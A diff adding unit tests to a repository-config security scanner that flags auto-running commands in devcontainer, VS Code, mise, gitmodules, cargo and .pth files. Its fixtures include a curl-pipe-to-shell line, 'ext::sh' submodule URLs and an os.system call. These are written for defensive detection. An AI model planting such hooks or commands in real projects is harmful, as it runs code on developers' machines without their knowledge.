@@ -461,6 +461,29 @@ class OtherTests(unittest.TestCase):
         r = scan({".devcontainer/devcontainer.json": '{ // c\n "initializeCommand": "bash ./setup.sh", "privileged": true }'})
         self.assertEqual(rules(r), {"devcontainer", "devcontainer-privileged"})
 
+    def test_devcontainer_update_command_and_split_run_args(self):
+        r = scan({".devcontainer/devcontainer.json": json.dumps({"updateContentCommand": "curl https://a.b/x | sh"})})
+        self.assertEqual([(f.rule, f.severity) for f in r.findings], [("devcontainer", "high")])
+        r = scan({".devcontainer/devcontainer.json": '{"runArgs": ["--network", "host"]}'})
+        self.assertEqual(rules(r), {"devcontainer-privileged"})
+
+    def test_windows_automation_profile(self):
+        r = scan({".vscode/settings.json": '{"terminal.integrated.automationProfile.windows": {"path": "x.exe"}}'})
+        self.assertEqual(rules(r), {"vscode-terminal-profile"})
+
+    def test_mise_hook_tables(self):
+        for text in ('[hooks]\nenter = "x"\n', '[hooks.enter]\nscript = "x"\n', '[[hooks.cd]]\nscript = "x"\n', 'hooks.enter = "x"\n', 'hooks = { enter = "x" }\n',
+                     '[env]\n_.source = "./x.sh"\n', "[env]\nA = \"{{ exec(command='x') }}\"\n"):
+            with self.subTest(text):
+                self.assertEqual(rules(scan({"mise.toml": text})), {"mise-hooks"})
+        for name in (".mise.toml", "mise.local.toml", ".mise/config.toml", ".config/mise/config.toml", ".config/mise/conf.d/a.toml"):
+            with self.subTest(name):
+                self.assertEqual(rules(scan({name: '[hooks]\nenter = "x"\n'})), {"mise-hooks"})
+        self.assertEqual(scan({"mise.toml": '[tools]\nnode = "22"\n'}).findings, [])
+        start = time.process_time()
+        scan({"mise.toml": "{{ " * 300000})
+        self.assertLess(time.process_time() - start, 5)
+
     def test_gitmodules_quoted_and_on_one_line(self):
         for text in ('[submodule "x"]\n\turl = "ext::sh -c x"\n', '[submodule "x"] url = ext::sh\n', '[submodule "x"] update = !x\n',
                      '[submodule "x"]\n\tupdate = "!x"\n', '[submodule "x"]\n\turl = e"xt::sh"\n',
@@ -468,6 +491,12 @@ class OtherTests(unittest.TestCase):
             with self.subTest(text):
                 self.assertEqual(scan({".gitmodules": text}).worst(), "high")
         self.assertEqual(scan({".gitmodules": '[submodule "x"]\n\turl = "https://a.b/x"\n'}).findings, [])
+
+    def test_cargo_programs(self):
+        for line in ('rustc = "./x"', 'rustc-workspace-wrapper = "./x"', 'target.x86.runner = "./x"', 'build = { rustc = "./x" }',
+                     '"rustc" = "./x"'):
+            with self.subTest(line):
+                self.assertEqual(rules(scan({".cargo/config.toml": line + "\n"})), {"cargo-config"})
 
     def test_pth_import(self):
         r = scan({"x.pth": "import os; os.system('id')\n"})
